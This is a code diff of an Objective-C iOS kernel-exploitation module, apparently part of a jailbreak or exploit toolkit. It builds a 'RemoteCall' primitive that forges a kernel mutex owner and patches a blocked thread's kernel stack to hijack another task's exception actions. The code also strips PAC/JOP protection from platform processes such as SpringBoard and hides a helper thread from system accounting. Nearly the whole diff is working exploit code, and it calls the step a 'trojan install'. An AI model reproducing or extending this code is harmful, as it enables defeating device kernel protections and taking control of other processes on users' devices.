@@ -1,16 +1,18 @@
-// Legacy 24B156 RemoteCall path used by the bundled Demo.
+// Legacy RemoteCall path used by the bundled Demo.
 
 #import <Foundation/Foundation.h>
 #import "krw_private.h"
 #import "rc_compat.h"
+#import "demo_target.h"
+#import "bulk_session_lease.h"
 #import <mach/mach.h>
 #import <mach/mach_port.h>
 #import <pthread.h>
 #import <dlfcn.h>
+#import <stdatomic.h>
 #import <string.h>
 #import <stdlib.h>
-#import <sys/sysctl.h>
-#import <sys/time.h>
+#import <ptrauth.h>
 
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
@@ -96,17 +98,27 @@ static uint64_t rc_unpac_ptr(uint64_t v)
     if (!v) return 0;
     // The kernel VA space is 39-bit wide: bits 63..39 are sign extension in
     // the clear, and the ptrauth discriminator replaces them after signing.
-    // 24B156 confirmed this: a signed kstackptr read back as
+    // A signed kstackptr can read back as
     // 0x0fc4eb676d48bf30, whose 40-bit mask lands outside any canonical
     // range while the 39-bit form 0xffffffe76d48bf30 is a 16K-aligned
     // saved-state block.  Keep bits 38..0 and sign-extend bit 38.
     return (v & 0x7FFFFFFFFFULL) | 0xFFFFFF8000000000ULL;
 }
 
+static uint64_t rc_callable_address(uint64_t value)
+{
+#if __has_feature(ptrauth_calls)
+    return (uint64_t)(uintptr_t)ptrauth_strip(
+        (void *)(uintptr_t)value, ptrauth_key_function_pointer);
+#else
+    return value;
+#endif
+}
+
 // ---------------------------------------------------------------------------
-// RemoteCall core for iOS 27.2.1 (24B156, A13)
+// RemoteCall core for the resolved legacy layout.
 //
-// Mechanism (same as darksword's TaskRop, offsets re-measured for 27):
+// Mechanism:
 //  1. A suspended syscall thread is pointed at thread_set_exception_ports()
 //     with a suspended dummy thread as its argument.  The dummy's lck_mtx
 //     owner field is set to this thread's ctid first, so the kernel blocks
@@ -125,36 +137,31 @@ static uint64_t rc_unpac_ptr(uint64_t v)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
-#define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
-#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
-#define RC_PROC_NAME            0x55c
-#define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
-#define RC_THREAD_T_TRO         0x408
-#define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
-#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
-#define RC_TRO_TASK             0x28
-#define RC_TRO_EXC_ACTIONS      0x30
-#define RC_THREAD_AST           0x424   // statically verified in ast_taken
-#define RC_CPU_DATA_P           0x1b0   // thread.machine.cpuDatap
-#define RC_CPU_ACTIVE_THREAD    0x30    // cpu_data.active_thread
-#define RC_CPU_PENDING_AST      0x4c    // cpu_data.cpu_pending_ast
-#define RC_THREAD_EXC_OSREASON  0x3a8
-#define RC_THREAD_EXC_CODE      0x3b0
-#define RC_THREAD_EXC_SUBCODE   0x3b8
-// 24B156 machine_thread starts at thread+0x100.  machine_thread_create
-// (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
-// task->disable_user_jop (task+0x358) is set, so in this build
-// ARM_MACHINE_THREAD_DISABLE_USER_JOP is bit 0.  thread+0x104..0x107 is the
-// alignment padding before machine.contextData at 0x108.  With the bit set,
+// These names keep the ported RemoteCall code compact. Every value comes
+// from the live layout that RCDemoResolveTarget proved before this path runs.
+#define RC_LAYOUT               (RCDemoCurrentLayout())
+#define RC_TASK_THREADS         (RC_LAYOUT->task_threads)
+#define RC_TASK_EXC_GUARD       (RC_LAYOUT->task_exc_guard)
+#define RC_THREAD_CHAIN         (RC_LAYOUT->thread_task_threads)
+#define RC_THREAD_T_TRO         (RC_LAYOUT->thread_t_tro)
+#define RC_THREAD_MUTEX_DATA    (RC_LAYOUT->thread_mutex_lck_mtx_data)
+#define RC_THREAD_CTID          (RC_LAYOUT->thread_ctid)
+#define RC_TRO_TASK             (RC_LAYOUT->thread_ro_task)
+#define RC_TRO_EXC_ACTIONS      (RC_LAYOUT->thread_ro_exc_actions)
+#define RC_THREAD_AST           (RC_LAYOUT->thread_ast)
+#define RC_THREAD_EXC_OSREASON  (RC_LAYOUT->thread_mach_exc_os_reason)
+#define RC_THREAD_EXC_CODE      (RC_LAYOUT->thread_mach_exc_code)
+#define RC_THREAD_EXC_SUBCODE   (RC_LAYOUT->thread_mach_exc_subcode)
+// machine_thread_create stores bit 0 when the task disables user JOP.
+// The four bytes after arm_machine_flags are alignment padding before
+// machine.contextData. With the bit set,
 // machine_thread_state_convert_{to,from}_user take the early NO_PTRAUTH
 // return and exception-reply states are applied without authenticating
 // pc/lr with the target's process JOP key -- required for platform tasks
 // such as SpringBoard, whose key a userland signer cannot reproduce.
-#define RC_THREAD_MACHINE_FLAGS 0x100
+#define RC_THREAD_MACHINE_FLAGS (RC_LAYOUT->thread_machine_flags)
 #define RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP 0x1
-// thread->options (uint16_t at thread+0xc8; verified in 24B156
-// thread_set_state_internal as `ldrsh w8,[x19,#0xc8]; tbz w8,#0x1f`).
+// thread->options is a uint16_t at the resolved byte offset.
 // TH_IN_MACH_EXCEPTION makes thread_set_state_allowed deny a cross-task
 // state change on a platform target and emit a *fatal* MACH_PORT guard
 // (reason 12, kGUARD_EXC_THREAD_SET_STATE class) -- that is what killed
@@ -163,8 +170,9 @@ static uint64_t rc_unpac_ptr(uint64_t v)
 // parked target before each reply is the sanctioned fast path the kernel
 // itself takes for same-task handlers.  It is a bit-CLEAR, so it needs the
 // exact zero store, not the max carrier.
-#define RC_THREAD_OPTIONS 0xc8
+#define RC_THREAD_OPTIONS (RC_LAYOUT->thread_options)
 #define RC_TH_IN_MACH_EXCEPTION 0x8000
+#define RC_TH_OPT_IDLE_THREAD 0x80
 
 #define RC_AST_MACH_EXCEPTION       0x1000
 #define RC_OS_REASON_GUARD          23
@@ -193,11 +201,9 @@ extern int pthread_create_suspended_np(pthread_t * __restrict,
     const pthread_attr_t * __restrict, void *(*)(void *), void *);
 extern mach_port_t pthread_mach_thread_np(pthread_t);
 
-// Kernel pointer accepted for reads.  The zone map's placement moves with
-// KASLR and the device's RAM: threads have been seen at 0xffffffdf (GEN1)
-// and at 0xffffffe5 (DATA) on different boots.  Accept the whole kernel area
-// below the image; actual mappedness is checked with kvtophys before every
-// read, which is safe (it only walks page tables).
+// Kernel pointer shape accepted for reads reached from validated live objects.
+// This range check does not prove that memory is mapped, so arbitrary stack or
+// structure words must not be dereferenced after only this check.
 static BOOL rc_kptr_ok(uint64_t v)
 {
     if (!v || (v >> 48) != 0xffff) return NO;
@@ -225,7 +231,7 @@ static uint32_t rc32_safe(uint64_t va)
     return v;
 }
 
-// Disable user JOP on a target thread (24B156).  Platform tasks have
+// Disable user JOP on a target thread. Platform tasks have
 // task->disable_user_jop clear, so their exception-reply state is PAC-signed
 // with a per-task JOP key that userland cannot reproduce.  The kernel's
 // conversion path instead honours a raw state once the target thread's
@@ -336,89 +342,129 @@ static uint64_t rc_thread_by_port(mach_port_t port)
     return rc_tro_of(thr) ? thr : 0;
 }
 
-// Compare a process name through the acknowledged bulk cache, whose copyout
-// window is only 16 bytes.  p_comm sits at 0x55c, so the aligned window at
-// 0x550 carries just the first four characters: most processes are rejected
-// after that one window, and only a prefix match spends the second window.
-// Returns 1 = match, 0 = different name, -1 = the window read failed.
-static int rc_proc_comm_check(uint64_t proc, const char *name)
+typedef struct {
+    _Atomic int phase;
+    _Atomic uint32_t threadPort;
+    _Atomic int result;
+    pthread_t pthread;
+    mach_port_t dummyThread;
+    mach_port_t exceptionPort;
+} rc_mutex_wake;
+
+enum {
+    RC_WAKE_STARTING,
+    RC_WAKE_READY,
+    RC_WAKE_RUN,
+    RC_WAKE_DONE,
+    RC_WAKE_CANCEL,
+    RC_WAKE_CANCELLED,
+};
+
+static void *rc_mutex_wake_thread(void *raw)
 {
-    const size_t off = RC_PROC_NAME & 0xF;         // 0xc
-    const size_t firstAvail = 16 - off;            // 4
-    size_t nlen = strlen(name);
-    if (nlen == 0) return 0;
-    if (nlen > firstAvail + 16) {                  // cannot be a p_comm
-        char buf[24] = {0};
-        if (nlen + 1 > sizeof(buf)) return 0;
-        if (!rc_read_safe(proc + RC_PROC_NAME, buf, nlen + 1)) return -1;
-        return strncmp(buf, name, nlen) == 0;
+    rc_mutex_wake *wake = raw;
+    atomic_store_explicit(&wake->threadPort, mach_thread_self(),
+                          memory_order_relaxed);
+    atomic_store_explicit(&wake->phase, RC_WAKE_READY, memory_order_release);
+    int phase = RC_WAKE_READY;
+    while (phase == RC_WAKE_READY) {
+        __asm__ volatile("yield");
+        phase = atomic_load_explicit(&wake->phase, memory_order_acquire);
     }
-    const uint64_t window = proc + (RC_PROC_NAME & ~0xFULL);
-    char first[16] = {0};
-    if (!rc_read_safe(window, first, sizeof(first))) return -1;
-    size_t check = nlen < firstAvail ? nlen : firstAvail;
-    if (memcmp(first + off, name, check) != 0) return 0;
-    if (nlen < firstAvail) return first[off + nlen] == '\0' ? 1 : 0;
-    char second[16] = {0};
-    if (!rc_read_safe(window + 16, second, sizeof(second))) return -1;
-    if (nlen == firstAvail) return second[0] == '\0' ? 1 : 0;
-    size_t rest = nlen - firstAvail;
-    if (rest > sizeof(second)) return 0;
-    if (memcmp(second, name + firstAvail, rest) != 0) return 0;
-    if (rest < sizeof(second)) return second[rest] == '\0' ? 1 : 0;
-    return 1;
+    if (phase == RC_WAKE_RUN) {
+        kern_return_t result = thread_set_exception_ports(
+            wake->dummyThread, 0, wake->exceptionPort,
+            RC_EXC_BEHAVIOR, ARM_THREAD_STATE64);
+        atomic_store_explicit(&wake->result, result, memory_order_relaxed);
+        atomic_store_explicit(&wake->phase, RC_WAKE_DONE,
+                              memory_order_release);
+    } else {
+        atomic_store_explicit(&wake->result, KERN_ABORTED,
+                              memory_order_relaxed);
+        atomic_store_explicit(&wake->phase, RC_WAKE_CANCELLED,
+                              memory_order_release);
+    }
+    return NULL;
 }
 
-static uint64_t rc_proc_by_name_once(const char *name)
+static void rc_mutex_wake_destroy(rc_mutex_wake *wake)
 {
-    uint64_t allproc = ksymbol(allproc);
-    if (!allproc) {
-        NSLog(@"[rc] proc: allproc symbol missing");
-        return 0;
+    if (!wake) return;
+    pthread_join(wake->pthread, NULL);
+    mach_port_t port = atomic_load_explicit(&wake->threadPort,
+                                            memory_order_relaxed);
+    if (MACH_PORT_VALID(port)) mach_port_deallocate(mach_task_self(), port);
+    free(wake);
+}
+
+static rc_mutex_wake *rc_mutex_wake_start(mach_port_t dummyThread,
+                                           mach_port_t exceptionPort,
+                                           uint32_t *ownerCtid)
+{
+    rc_mutex_wake *wake = calloc(1, sizeof(*wake));
+    if (!wake) return NULL;
+    wake->dummyThread = dummyThread;
+    wake->exceptionPort = exceptionPort;
+    if (pthread_create(&wake->pthread, NULL, rc_mutex_wake_thread, wake)) {
+        free(wake);
+        return NULL;
     }
-    static BOOL loggedAllproc;
-    if (!loggedAllproc) {
-        loggedAllproc = YES;
-        uint64_t slide = gSystemInfo.kernelConstant.slide;
-        NSLog(@"[rc] allproc=%#llx slide=%#llx static_allproc=%#llx",
-              allproc, slide, allproc - slide);
+    for (unsigned tick = 0; tick < 200; ++tick) {
+        if (atomic_load_explicit(&wake->phase, memory_order_acquire) ==
+            RC_WAKE_READY) break;
+        usleep(10000);
     }
-    uint64_t cur = kread_ptr(allproc);
-    for (int i = 0; cur && i < 2048; i++) {
-        int match = -1;
-        // Single reads fail transiently (one failed model load used to end
-        // the walk after ~50 procs); retry the name and the list pointer a
-        // few times before giving up on that particular read.
-        for (int t = 0; t < 3 && match < 0; t++) {
-            match = rc_proc_comm_check(cur, name);
-            if (match < 0) usleep(50000);
-        }
-        if (match == 1) return cur;
-        uint64_t next = 0;
-        for (int t = 0; t < 3 && !next; t++) {
-            next = kread64(cur);
-            if (!next) usleep(50000);
-        }
-        if (!next || next == cur || next == allproc) break;
-        cur = next;
-        if ((i & 0x7f) == 0x7f) {
-            NSLog(@"[rc] proc: walk %d cur=%#llx", i + 1, cur);
-        }
+    mach_port_t port = atomic_load_explicit(&wake->threadPort,
+                                            memory_order_acquire);
+    uint64_t thread = MACH_PORT_VALID(port) ? rc_thread_by_port(port) : 0;
+    uint32_t ctid = thread ? rc32_safe(thread + RC_THREAD_CTID) : 0;
+    if (!thread || !ctid || ctid >= RC_LOCK_RELEASE) {
+        atomic_store_explicit(&wake->phase, RC_WAKE_CANCEL,
+                              memory_order_release);
+        rc_mutex_wake_destroy(wake);
+        return NULL;
     }
-    return 0;
+    *ownerCtid = ctid;
+    return wake;
+}
+
+static void rc_mutex_wake_cancel(rc_mutex_wake *wake)
+{
+    if (!wake) return;
+    atomic_store_explicit(&wake->phase, RC_WAKE_CANCEL,
+                          memory_order_release);
+    rc_mutex_wake_destroy(wake);
+}
+
+static kern_return_t rc_mutex_wake_issue(rc_mutex_wake *wake)
+{
+    if (!wake || atomic_load_explicit(&wake->phase, memory_order_acquire) !=
+        RC_WAKE_READY) return KERN_FAILURE;
+    atomic_store_explicit(&wake->phase, RC_WAKE_RUN, memory_order_release);
+    for (unsigned tick = 0; tick < 500; ++tick) {
+        if (atomic_load_explicit(&wake->phase, memory_order_acquire) ==
+            RC_WAKE_DONE) break;
+        usleep(10000);
+    }
+    if (atomic_load_explicit(&wake->phase, memory_order_acquire) !=
+        RC_WAKE_DONE) return KERN_OPERATION_TIMED_OUT;
+    kern_return_t result = atomic_load_explicit(&wake->result,
+                                                memory_order_relaxed);
+    rc_mutex_wake_destroy(wake);
+    return result;
 }
 
 static uint64_t rc_proc_by_name(const char *name)
 {
-    for (int attempt = 0; attempt < 3; attempt++) {
-        uint64_t proc = rc_proc_by_name_once(name);
-        if (proc) return proc;
-        if (attempt < 2) {
-            NSLog(@"[rc] proc: %s walk incomplete, retry %d", name, attempt + 1);
-            sleep(1);
-        }
+    pid_t pid = RCDemoPIDForName(name);
+    uint64_t proc = 0;
+    NSString *error = nil;
+    if (pid <= 1 || !RCDemoResolveProcByPID(pid, &proc, &error)) {
+        NSLog(@"[rc] proc: %s lookup failed: %@", name,
+              error ?: @"process was not found");
+        return 0;
     }
-    return 0;
+    return proc;
 }
 
 static int rc_task_threads2(uint64_t task, uint64_t *out, int max)
@@ -439,20 +485,15 @@ static int rc_task_threads2(uint64_t task, uint64_t *out, int max)
     return count;
 }
 
-// The blocked syscall thread's kernel saved state.  24B156 keeps
-// machine.kstackptr at thread+0x150: the context-switch path does
-// `add x2, x0, #0x150; ldr x1, [x2]; autda x1, x2` (modifier 0x6d42<<48)
-// and restores x19-x28 from [x1], fp/lr at 0x50/0x58 and sp at [x1+0x60].
-// The field is written on the first switch-in, so it reads zero while the
-// pthread is still suspended; it must be sampled after the syscall thread
-// has entered the kernel and blocked.  The stored value is PAC-signed and
-// the kernel VA space is 39-bit, so rc_unpac_ptr recovers it exactly.
+// The field is written on the first context switch, so it reads zero while
+// the pthread is suspended. The live layout supplies the byte offset. The
+// stored pointer is signed, and rc_unpac_ptr recovers its 39-bit address.
 static uint64_t rc_stack_saved_state(uint64_t thread)
 {
     if (!rc_kptr_ok(thread)) return 0;
     uint64_t rawv = 0;
     for (int attempt = 0; attempt < 80; attempt++) {
-        rawv = rc64_fast(thread + 0x150);
+        rawv = rc64_fast(thread + RC_LAYOUT->thread_machine_kstackptr);
         if (rawv) break;
         usleep(25000);
     }
@@ -465,77 +506,127 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
     return unp;
 }
 
-// thread_set_exception_ports_internal (0xfffffff00a16525c, 24B156) fetches
-// tro = get_thread_ro(thread) before the inlined lck_mtx_lock and keeps it
-// in x27 across the blocking slow-path call at 0xa165388; the post-lock
-// code loads [x27,#0x30] (tro_exc_actions).  struct arm_kernel_saved_state
-// stores x19..x28 at offsets 0x00..0x48, so the blocked thread's tro local
-// is exactly the qword at kstackptr+0x40.  Overwrite that one slot: the
-// wake-up restores x27 from it and the syscall installs our action on the
-// target's thread_ro.  One 8-byte store; no kernel-stack read is performed
-// (bulk-reading a stack page wedges the transport).
-// thread_set_exception_ports_internal calls lck_mtx_lock at 0xa165388 and
-// continues at 0xa16538c.  lck_mtx_lock (0xa16d09c) saves the incoming x27
-// (the tro pointer) at [sp+0x18] (stp x28,x27,[sp,#0x10]) and then reuses
-// x27 as scratch, so the
-// register slot in the context-saved state carries the callee's value, not
-// tro.  The frame is found by its saved return address; with
-// fp = sp+0x60 the spill sits at fp-0x48.
-#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
-#define RC_MTX_X27_SPILL_FROM_FP (-0x48)
-
-static uint64_t rc_find_spilled_tro(uint64_t kstack)
+// The blocked frame contains a pointer copied from the dummy thread. Compare
+// it only with pointers read from that thread's validated t_tro field. A stack
+// word can have a kernel-shaped bit pattern without naming mapped memory, so
+// dereferencing an untrusted candidate can panic the device.
+static BOOL rc_same_kernel_pointer(uint64_t candidate, uint64_t trusted)
 {
-    uint64_t fp = rc64_safe(kstack + 0x50);
-    uint64_t sp = rc64_safe(kstack + 0x60);
-    uint64_t slide = gSystemInfo.kernelConstant.slide;
-    uint64_t wantLr = RC_LR_AFTER_MTX_LOCK + slide;
-    NSLog(@"[rc] install: saved fp=%#llx sp=%#llx slide=%#llx wantLr=%#llx",
-          fp, sp, slide, wantLr);
-    for (int i = 0; i < 20; i++) {
-        if (!rc_kptr_ok(fp) || fp <= sp || fp >= kstack) break;
-        uint64_t lr = rc_unpac_ptr(rc64_safe(fp + 8));
-        uint64_t prev = rc_unpac_ptr(rc64_safe(fp));
-        if (!(i & 3) || lr == wantLr) {
-            NSLog(@"[rc] install: frame %d fp=%#llx lr=%#llx", i, fp, lr);
+    return candidate && trusted &&
+        rc_unpac_ptr(candidate) == rc_unpac_ptr(trusted);
+}
+
+static BOOL rc_matches_dummy_tro(uint64_t candidate, uint64_t initialTro,
+                                 uint64_t currentTro)
+{
+    return rc_same_kernel_pointer(candidate, initialTro) ||
+        rc_same_kernel_pointer(candidate, currentTro);
+}
+
+static uint64_t rc_find_spilled_tro(uint64_t kstack, uint64_t initialTro,
+                                    uint64_t currentTro,
+                                    uint64_t *savedTro)
+{
+    uint64_t sp = rc_unpac_ptr(rc64_safe(kstack +
+        RC_LAYOUT->arm_kernel_saved_state_sp));
+    uint64_t wantedLR = RC_LAYOUT->tro_lock_return;
+    int32_t spillFromFP = RC_LAYOUT->tro_spill_from_fp;
+    const uint64_t stackSize = 0x4000;
+    uint64_t stackBase = kstack & ~(stackSize - 1);
+    uint64_t stackEnd = stackBase + stackSize;
+    if (!rc_kptr_ok(sp) || !rc_kptr_ok(stackEnd - 1) || sp < stackBase ||
+        sp >= kstack || kstack >= stackEnd || (sp & 7) || (kstack & 7)) {
+        return 0;
+    }
+    size_t size = (size_t)(stackEnd - sp);
+    if (size < 0x80 || size > stackSize) return 0;
+
+    // The scheduler does not guarantee a complete linked FP chain. Search the
+    // assigned 16,384-byte kernel stack from saved SP to its exclusive end for
+    // the exact post-lock return address. kstack points inside the allocation
+    // at the saved context, so stopping there can omit the allocation's final
+    // bytes. The return word is at FP+8, and the decoded signed byte offset
+    // selects X27's spill within the same mapped range.
+    uint8_t *bytes = malloc(size);
+    if (!bytes || kreadbuf(sp, bytes, size) != 0) {
+        free(bytes);
+        return 0;
+    }
+    uint64_t returnSlot = 0;
+    uint64_t pointerSlot = 0;
+    uint64_t returnValue = 0;
+    uint64_t pointerValue = 0;
+    unsigned returnMatches = 0;
+    unsigned pointerMatches = 0;
+    for (size_t offset = 0; offset + 8 <= size; offset += 8) {
+        uint64_t value = 0;
+        memcpy(&value, bytes + offset, sizeof(value));
+        if (rc_matches_dummy_tro(value, initialTro, currentTro)) {
+            pointerSlot = sp + offset;
+            pointerValue = value;
+            ++pointerMatches;
         }
-        if (lr == wantLr) {
-            return fp + RC_MTX_X27_SPILL_FROM_FP;
-        }
-        fp = prev;
+        if (offset < 8 || rc_unpac_ptr(value) != wantedLR) continue;
+        uint64_t fp = sp + offset - 8;
+        uint64_t slot = (uint64_t)((int64_t)fp + spillFromFP);
+        if (slot < sp || slot + 8 > stackEnd || (slot & 7)) continue;
+        uint64_t spilled = 0;
+        memcpy(&spilled, bytes + (size_t)(slot - sp), sizeof(spilled));
+        if (!rc_kptr_ok(rc_unpac_ptr(spilled))) continue;
+        returnSlot = slot;
+        returnValue = spilled;
+        ++returnMatches;
+    }
+    free(bytes);
+    NSLog(@"[rc] install: stack sp=%#llx end=%#llx bytes=%zu returns=%u "
+          "pointers=%u", sp, stackEnd, size, returnMatches, pointerMatches);
+    if (returnMatches == 1) {
+        *savedTro = returnValue;
+        return returnSlot;
+    }
+    if (returnMatches == 0 && pointerMatches == 1) {
+        *savedTro = pointerValue;
+        return pointerSlot;
     }
     return 0;
+}
+
+// Power accounting skips an idle thread before taking its internal mutex.
+// The suspended dummy never runs, so this bit is safe for its process lifetime
+// and prevents system monitors from joining the forged-mutex wait.
+static BOOL rc_hide_dummy_from_accounting(uint64_t thread)
+{
+    uint64_t address = thread + RC_THREAD_OPTIONS;
+    for (unsigned attempt = 0; attempt < 4; ++attempt) {
+        uint64_t options = rc64_safe(address);
+        if (options & RC_TH_OPT_IDLE_THREAD) return YES;
+        int status = krw_kmax64(address, options | RC_TH_OPT_IDLE_THREAD);
+        uint64_t readback = rc64_safe(address);
+        NSLog(@"[rc] install: dummy idle r=%d options=%#llx", status,
+              readback);
+        if (status == KRWStatusOK &&
+            (readback & RC_TH_OPT_IDLE_THREAD)) return YES;
+    }
+    return NO;
 }
 
 static BOOL rc_patch_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro)
 {
     NSLog(@"[rc] install: patch slot=%#llx old=%#llx new=%#llx", slot, dummyTro,
           targetTro);
-    // Canary: max(slot, dummyTro-1) stores the needle back unchanged, so a
-    // successful carrier load proves a stack address is accepted without
-    // altering the blocked thread's state.
-    int c = krw_kmax64(slot, dummyTro - 1);
-    NSLog(@"[rc] install: x27 canary r=%d", c);
-    if (c != 0) return NO;
-    if (targetTro > dummyTro) {
-        int r = krw_kmax64(slot, targetTro);
-        NSLog(@"[rc] install: x27 max r=%d", r);
-        return r == 0;
-    }
     int r = krw_kwrite64_exact(slot, targetTro);
     NSLog(@"[rc] install: x27 exact r=%d", r);
-    if (r != 0) {
-        // The composed route clears the target first; put the needle back so
-        // a released thread never resumes with a null tro.
-        int rr = krw_kmax64(slot, dummyTro);
+    if (r != 0 || rc64_safe(slot) != targetTro) {
+        // Put the needle back so a released thread never resumes with a bad
+        // thread_ro pointer.
+        int rr = krw_kwrite64_exact(slot, dummyTro);
         NSLog(@"[rc] install: x27 restore r=%d", rr);
         return NO;
     }
     return YES;
 }
 
-// Defined in the session section; the installer bootstraps the syscall
-// thread through the exception-reply path.
+// Defined in the session section.
 static BOOL rc_wait_exception(mach_port_t port, rc_exception_message *exc,
                               int timeoutMs);
 static void rc_reply(rc_exception_message *exc, rc_thread_state64 *state);
@@ -544,6 +635,11 @@ static void rc_reply(rc_exception_message *exc, rc_thread_state64 *state);
 // in this process would corrupt kernel lock state and a process exit while
 // the fake-owned mutex still has a waiter can hang the system.
 static int g_rcSessionUnsafe = 0;
+
+BOOL rc_session_unsafe(void)
+{
+    return g_rcSessionUnsafe != 0;
+}
 
 // Run the trojan install.  Returns YES when the target tro's actions were
 // verified to point at exPort.
@@ -556,7 +652,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     }
     void *dummyFn = dlsym(RTLD_DEFAULT, "getpid");
     void *callFn = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
-    if (!dummyFn || !callFn) return NO;
+    void *exitFn = dlsym(RTLD_DEFAULT, "pthread_exit");
+    if (!dummyFn || !callFn || !exitFn) return NO;
 
     // --- resolve the dummy thread (its tro is the needle) ------------------
     pthread_t dummyPt = NULL;
@@ -569,124 +666,143 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         return NO;
     }
     uint64_t dummyTro = rc64_fast(dummyThread + RC_THREAD_T_TRO);
-    // Diagnostic: prove whether the atomic-max carrier lands a high-half-only
-    // change, on the harmless suspended dummy's ast qword.
-    {
-        uint64_t dq = rc64_safe(dummyThread + RC_THREAD_AST - 4);
-        uint64_t dnq = dq | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-        int tr = krw_kmax64(dummyThread + RC_THREAD_AST - 4, dnq);
-        uint64_t db = rc64_safe(dummyThread + RC_THREAD_AST - 4);
-        NSLog(@"[rc] astcarrier: q=%#llx r=%d back=%#llx", dq, tr, db);
-    }
-    // The fake owner is this installer thread (upstream's g_RC_selfThreadCtid):
-    // lck_mtx_lock only parks the contended thread on the mutex turnstile when
-    // the recorded owner is a *running* thread.  With a suspended owner the
-    // waiter stays runnable in the kernel, never saves tro on its stack, and
-    // the released syscall completes with the real dummy tro.
-    uint64_t selfThread = rc_thread_by_port(mach_thread_self());
-    uint32_t ownerCtid = selfThread ? rc32_safe(selfThread + RC_THREAD_CTID) : 0;
     uint64_t mutexQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     uint32_t mutexData = (uint32_t)mutexQword;
     uint32_t mutexTail = (uint32_t)(mutexQword >> 32);
-    NSLog(@"[rc] install: dummy=%#llx tro=%#llx self=%#llx ctid=%u "
-          "mutex=%#x tail=%#x", dummyThread, dummyTro, selfThread, ownerCtid,
-          mutexData, mutexTail);
-    if (!dummyTro || !ownerCtid || ownerCtid >= RC_LOCK_RELEASE ||
-        mutexData != 0 || mutexTail != 0) {
+    NSLog(@"[rc] install: dummy=%#llx tro=%#llx mutex=%#x tail=%#x",
+          dummyThread, dummyTro, mutexData, mutexTail);
+    if (!dummyTro || mutexData != 0 || mutexTail != 0) {
         NSLog(@"[rc] install: dummy state not usable");
         return NO;
     }
+    if (!rc_hide_dummy_from_accounting(dummyThread)) return NO;
 
     usleep(250000);
 
     // --- create the syscall thread; its stack is read after it blocks ------
     pthread_t callPt = NULL;
     if (pthread_create_suspended_np(&callPt, NULL,
-            (void *(*)(void *))0x1, NULL) != 0) return NO;
+            (void *(*)(void *))callFn, NULL) != 0) return NO;
     mach_port_t callPort = pthread_mach_thread_np(callPt);
     uint64_t callThread = rc_thread_by_port(callPort);
     if (!callThread) {
         NSLog(@"[rc] install: cannot resolve call thread");
+        pthread_cancel(callPt);
         return NO;
     }
     NSLog(@"[rc] install: call thread=%#llx (stack read post-block)",
           callThread);
+    arm_thread_state64_t callState = {0};
+    mach_msg_type_number_t callStateCount = ARM_THREAD_STATE64_COUNT;
+    kern_return_t stateKr = thread_get_state(callPort, ARM_THREAD_STATE64,
+        (thread_state_t)&callState, &callStateCount);
+    if (stateKr != KERN_SUCCESS) {
+        pthread_cancel(callPt);
+        return NO;
+    }
+    // The caller supplies these function pointers. Apple's helpers preserve
+    // the suspended thread's user diversifier and sign PC and LR for that
+    // thread before thread_set_state consumes them.
+    arm_thread_state64_set_pc_fptr(callState, callFn);
+    arm_thread_state64_set_lr_fptr(callState, exitFn);
+    callState.__x[0] = dummyPort;
+    callState.__x[1] = RC_INSTALL_MASK;
+    callState.__x[2] = exPort;
+    callState.__x[3] = RC_EXC_BEHAVIOR;
+    callState.__x[4] = ARM_THREAD_STATE64;
+    stateKr = thread_set_state(callPort, ARM_THREAD_STATE64,
+        (thread_state_t)&callState, ARM_THREAD_STATE64_COUNT);
+    if (stateKr != KERN_SUCCESS) {
+        pthread_cancel(callPt);
+        return NO;
+    }
     usleep(250000);
+
+    // The recorded owner must be the same thread that performs the real
+    // lock/unlock wake. Keep a dedicated owner in a user-space loop while the
+    // controller reads and patches the blocked helper.
+    uint32_t ownerCtid = 0;
+    rc_mutex_wake *wake = rc_mutex_wake_start(dummyPort, exPort, &ownerCtid);
+    if (!wake) {
+        NSLog(@"[rc] install: dedicated wake thread failed");
+        pthread_cancel(callPt);
+        return NO;
+    }
+    NSLog(@"[rc] install: dedicated owner ctid=%u", ownerCtid);
 
     // --- arm the block: dummy mutex looks owned by our live thread ---------
     int mr = krw_kmax64(dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
     uint32_t mutexNow = rc32_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     NSLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
-    if (mr != 0 || mutexNow != ownerCtid) return NO;
-
-    // --- bootstrap the syscall thread through the exception-reply path -----
-    mach_port_t callMon = rc_create_exception_port();
-    kern_return_t setKr = thread_set_exception_ports(callPort,
-        EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT,
-        callMon, RC_EXC_BEHAVIOR, ARM_THREAD_STATE64);
-    kern_return_t resKr = thread_resume(callPort);
-    rc_exception_message bootExc;
-    BOOL gotFault = callMon && rc_wait_exception(callMon, &bootExc, 5000);
-    NSLog(@"[rc] install: bootstrap set=%#x resume=%#x fault=%d pc=%#llx "
-          "sp=%#llx", setKr, resKr, gotFault,
-          gotFault ? bootExc.threadState.__pc : 0,
-          gotFault ? bootExc.threadState.__sp : 0);
-    if (setKr != KERN_SUCCESS || resKr != KERN_SUCCESS || !gotFault) {
-        uint64_t rel = RC_LOCK_RELEASE;
-        krw_kwritebuf(dummyThread + RC_THREAD_MUTEX_DATA, &rel, 8);
+    if (mr != 0 || mutexNow != ownerCtid) {
+        rc_mutex_wake_cancel(wake);
+        pthread_cancel(callPt);
         return NO;
     }
-    rc_thread_state64 st = bootExc.threadState;
